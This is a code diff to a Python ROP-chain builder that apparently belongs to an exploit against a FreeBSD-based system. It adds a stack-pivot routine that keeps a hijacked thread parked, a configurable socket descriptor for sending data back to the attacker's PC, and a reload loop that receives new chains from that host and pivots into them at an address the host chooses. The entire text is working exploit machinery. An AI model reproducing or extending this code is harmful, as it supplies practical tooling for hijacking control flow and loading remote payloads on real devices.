@@ -176,9 +176,10 @@ def _build_aio_reqs(count, fd=0xFFFFFFFF, nbyte=0, buf_addr=0, result_addr=0):
 # ═══════════════════════════════════════════════════════════════════
 
 class Rop:
-    def __init__(self, N, LC, LK_base, base_addr):
+    def __init__(self, N, LC, LK_base, base_addr, conn_fd_loc=None):
         self.N, self.LC, self.LK_base = N, LC, LK_base
         self.base = base_addr
+        self.conn_fd_loc = conn_fd_loc if conn_fd_loc is not None else N + N_OFF_CONN_FD
         self.buf = bytearray()
         self._links = []
         self._has_ending = False
@@ -377,10 +378,24 @@ class Rop:
         self.qw(self.LK_base + LK['clean_syscall'])
 
     def halt(self):
-        if (self.pos() // 8) % 2 == 0:
-            self.nop()
+        """Park this ROP thread even if a signal interrupts usleep().
+
+        LC_PIVOT loads RSP from [RDI+0x38], then pops RDI and returns. Its
+        fake frame below resets RSP to the qword before the sleep sequence;
+        the pop consumes that qword and ret enters the sequence again.
+        """
+        dummy_off = self.pos()
+        self.nop()
         self.sleep(0x7FFFFFFF)
+        frame_slot = self.pos() + 8
+        self.pop_rdi(0)
+        self.pivot()
+
+        frame_off = self.zeros(0x40)
+        self.set(frame_slot, self.addr(frame_off))
+        self.set(frame_off + 0x38, self.addr(dummy_off))
         self._has_ending = True
+        return dummy_off, frame_off
 
     def exit_thread(self):
         """Cleanly terminate the current thread via thr_exit(NULL).
@@ -437,7 +452,7 @@ class Rop:
         """Send `length` bytes to PC via the exploit's TCP connection.
         Returns the buf_slot offset — caller patches it with r.set(buf_slot, r.addr(data)).
         Call AFTER emitting all code that produces the data to send."""
-        conn_fd_loc = self.N + N_OFF_CONN_FD
+        conn_fd_loc = self.conn_fd_loc
         self.align()
         _mcpy_dst = self.pos() + 8
         self.pop_rdi(0)
@@ -461,9 +476,10 @@ class Rop:
         pre_sleep_us: microseconds to sleep before read(), giving TCP time
             to reassemble multi-segment chains (0 = no sleep).
         Emits code + data; call AFTER all other code, BEFORE r.build().
-        Returns nothing — this is a terminal sequence (never returns)."""
+        Returns the receive-buffer and pivot operand slots for diagnostic
+        variants; at runtime this is a terminal sequence (never returns)."""
         if conn_fd_loc is None:
-            conn_fd_loc = self.N + N_OFF_CONN_FD
+            conn_fd_loc = self.conn_fd_loc
 
         if pre_sleep_us:
             self.sleep(pre_sleep_us)
@@ -504,6 +520,31 @@ class Rop:
         self.set(rsi_recv, dest)
         self.set(pivot_slot, dest)
         self._has_ending = True
+        return rsi_recv, pivot_slot
+
+    def reload_loop_selected(self, size=0x10000, conn_fd_loc=None):
+        """Reload at an address received from the host into this chain's data.
+
+        The caller places an 8-byte address after the terminal reload code and
+        patches the returned source slots to point to it. Copying that address
+        into both future operands keeps recvfrom and the pivot in sync.
+        """
+        source_slots = []
+        dest_slots = []
+        for _ in range(2):
+            self.align()
+            dest_slots.append(self.pos() + 8)
+            self.pop_rdi(0)
+            source_slots.append(self.pos() + 8)
+            self.pop_rsi(0)
+            self.pop_rdx(8)
+            self.call_n(N_PLT_MEMCPY)
+
+        recv_slot, pivot_slot = self.reload_loop(
+            0, size=size, conn_fd_loc=conn_fd_loc)
+        self.set(dest_slots[0], self.addr(recv_slot))
+        self.set(dest_slots[1], self.addr(pivot_slot))
+        return source_slots
 
     def store_slot(self):
         off = self.pos() + 8
